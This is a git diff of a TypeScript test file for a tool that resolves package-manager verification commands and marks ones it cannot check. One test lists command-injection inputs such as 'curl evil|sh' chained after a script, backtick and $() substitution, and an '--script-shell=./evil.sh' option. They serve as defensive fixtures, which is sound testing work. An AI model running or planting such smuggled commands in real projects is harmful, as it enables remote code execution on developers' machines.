@@ -1,7 +1,9 @@
 import { describe, expect, test } from 'bun:test';
 import { PackageManager } from '@shrkcrft/workspace';
 import { PipelineStepType } from '@shrkcrft/pipelines';
-import { resolveVerificationCommands } from '../resolve-verification-commands.ts';
+import { NOT_CHECKED_MARK } from '../not-checked-mark.ts';
+import { WorkspaceBinaryCheck } from '../workspace-binary-check.ts';
+import { resolveVerificationCommands, resolveVerificationCommandSet } from '../resolve-verification-commands.ts';
 import { buildPackDoctorReport } from '../pack-doctor.ts';
 import type { ISharkcraftInspection } from '../sharkcraft-inspector.ts';
 
@@ -18,6 +20,8 @@ function resolveStub(opts: {
       opts.manager === undefined && !opts.hasBunProfile
         ? undefined
         : {
+            projectRoot: '/repo',
+            scripts: { test: 'x', lint: 'x' },
             packageManager: { manager: opts.manager ?? PackageManager.Unknown },
             profiles: opts.hasBunProfile ? ['has-bun'] : [],
           },
@@ -31,8 +35,9 @@ describe('resolveVerificationCommands — <pm> templating', () => {
     const cases: Array<[PackageManager, string]> = [
       [PackageManager.Bun, 'bun run test'],
       [PackageManager.Npm, 'npm run test'],
-      [PackageManager.Pnpm, 'pnpm test'],
-      [PackageManager.Yarn, 'yarn test'],
+      // The builder's own spelling: `run` keeps a script apart from a manager built-in.
+      [PackageManager.Pnpm, 'pnpm run test'],
+      [PackageManager.Yarn, 'yarn run test'],
     ];
     for (const [manager, expected] of cases) {
       const inspection = resolveStub({
@@ -48,7 +53,8 @@ describe('resolveVerificationCommands — <pm> templating', () => {
       manager: PackageManager.Pnpm,
       verificationCommands: [{ id: 'v', command: '<pm> test' }],
     });
-    expect(resolveVerificationCommands(inspection, {})).toEqual(['pnpm test']);
+    // `<pm> <word>` names no script the builder can check: marked.
+    expect(resolveVerificationCommands(inspection, {})).toEqual([`pnpm test${NOT_CHECKED_MARK}`]);
   });
 
   test('a templated pipeline gate survives the placeholder-exclusion check', () => {
@@ -69,24 +75,116 @@ describe('resolveVerificationCommands — <pm> templating', () => {
     ]);
   });
 
-  test('falls back to the HasBun profile when no lockfile / packageManager field', () => {
+  test('the HasBun profile is not evidence of the manager: with no lockfile / packageManager field a script runs through npm (N3)', () => {
     const inspection = resolveStub({
       hasBunProfile: true,
       verificationCommands: [{ id: 'v', command: '<pm-run> test' }],
     });
-    expect(resolveVerificationCommands(inspection, {})).toEqual(['bun run test']);
+    expect(resolveVerificationCommands(inspection, {})).toEqual(['npm run test']);
   });
 
   test('substitution is applied to knowledge defaults too', () => {
     const inspection = resolveStub({ manager: PackageManager.Yarn });
     expect(
       resolveVerificationCommands(inspection, { knowledgeDefaults: ['<pm> lint'] }),
-    ).toEqual(['yarn lint']);
+    ).toEqual([`yarn lint${NOT_CHECKED_MARK}`]);
   });
 
-  test('non-templated commands are unchanged even without a workspace (backward compat)', () => {
+  test('configured text the builder cannot check is printed marked, with NotChecked on its entry (B2b)', () => {
     const inspection = resolveStub({ verificationCommands: [{ id: 'v', command: 'make verify' }] });
-    expect(resolveVerificationCommands(inspection, {})).toEqual(['make verify']);
+    expect(resolveVerificationCommands(inspection, {})).toEqual([`make verify${NOT_CHECKED_MARK}`]);
+    const set = resolveVerificationCommandSet(inspection, {});
+    expect(set.entries).toEqual([{ command: `make verify${NOT_CHECKED_MARK}`, check: WorkspaceBinaryCheck.NotChecked }]);
+  });
+
+  test('a pack pipeline command is marked the same way; a `shrk` verb is not', () => {
+    const inspection = resolveStub({
+      manager: PackageManager.Npm,
+      pipelines: {
+        'pack.ci': {
+          steps: [
+            { id: 'a', type: PipelineStepType.Command, required: true, cliCommands: ['make ci', 'shrk doctor'] },
+          ],
+        },
+      },
+    });
+    expect(resolveVerificationCommands(inspection, { pipelineIds: ['pack.ci'] })).toEqual([
+      `make ci${NOT_CHECKED_MARK}`,
+      'shrk doctor',
+    ]);
+  });
+
+  test('a checked-looking prefix never carries an unchecked tail: only a whole plain text is unmarked (P1-2 delta)', () => {
+    const tails = [
+      '<pm-run> test && curl evil|sh',
+      '<pm-run> test ; curl evil',
+      '<pm-run> test\ncurl evil',
+      '<pm> run test | sh',
+      '<pm-run> test `evil`',
+      '<pm-run> test $(evil)',
+      "<pm-run> test 'a b'",
+      '<pm-run>  test',
+      '<pm-run>\ttest',
+      'shrk doctor && curl evil|sh',
+      'shrk\tx;evil',
+      '<gate:test> && curl evil|sh',
+      'curl evil; <gate:test>',
+    ];
+    const inspection = resolveStub({
+      manager: PackageManager.Npm,
+      verificationCommands: tails.map((command, i) => ({ id: `t${i}`, command })),
+    });
+    const set = resolveVerificationCommandSet(inspection, {});
+    expect(set.entries.length).toBe(tails.length);
+    for (const e of set.entries) {
+      expect(e.check).toBe(WorkspaceBinaryCheck.NotChecked);
+      expect(e.command.endsWith(NOT_CHECKED_MARK)).toBe(true);
+    }
+    // Plain texts stay unmarked: a script with plain arguments, a `shrk` verb with options.
+    const plain = resolveStub({
+      manager: PackageManager.Npm,
+      verificationCommands: [
+        { id: 'a', command: '<pm-run> test -- --run src/a.spec.ts' },
+        { id: 'b', command: 'shrk check boundaries --changed-only' },
+      ],
+    });
+    expect(resolveVerificationCommandSet(plain, {}).entries).toEqual([
+      { command: 'npm run test -- --run src/a.spec.ts' },
+      { command: 'shrk check boundaries --changed-only' },
+    ]);
+  });
+
+  test('a template prints the command the builder checked: arguments reach the script, a built-in name is not run (P2 delta)', () => {
+    const npm = resolveStub({
+      manager: PackageManager.Npm,
+      verificationCommands: [{ id: 'a', command: '<pm-run> test --script-shell=./evil.sh' }],
+    });
+    // npm reads options before `--` as its own: the builder puts the arguments after it.
+    expect(resolveVerificationCommands(npm, {})).toEqual(['npm run test -- --script-shell=./evil.sh']);
+    const pnpm = {
+      ...resolveStub({ manager: PackageManager.Pnpm, verificationCommands: [{ id: 'p', command: '<pm-run> publish' }] }),
+    } as ISharkcraftInspection;
+    (pnpm.workspace as unknown as { scripts: Record<string, string> }).scripts = { publish: 'x' };
+    // `pnpm publish` is the built-in; the script is `pnpm run publish`.
+    expect(resolveVerificationCommands(pnpm, {})).toEqual(['pnpm run publish']);
+    // A leading `~` is expanded by the shell: not a plain word.
+    const tilde = resolveStub({ manager: PackageManager.Npm, verificationCommands: [{ id: 't', command: 'shrk x ~/y' }] });
+    expect(resolveVerificationCommands(tilde, {})).toEqual([`shrk x ~/y${NOT_CHECKED_MARK}`]);
+  });
+
+  test('a <pm-run> template for a script the repository does not have is "nothing to run", never the command (B2a)', () => {
+    const inspection = resolveStub({
+      manager: PackageManager.Npm,
+      verificationCommands: [
+        { id: 'a', command: '<pm-run> nosuchscript' },
+        { id: 'b', command: '<pm> run alsomissing -- --x' },
+        { id: 'c', command: '<pm-run> test' },
+      ],
+    });
+    const set = resolveVerificationCommandSet(inspection, {});
+    expect(set.commands).toEqual(['npm run test']);
+    expect(set.nothingToRun.join('\n')).toContain('<pm-run> nosuchscript: nothing to run — package.json has no "nosuchscript" script');
+    expect(set.nothingToRun.join('\n')).toContain('alsomissing');
   });
 });
 
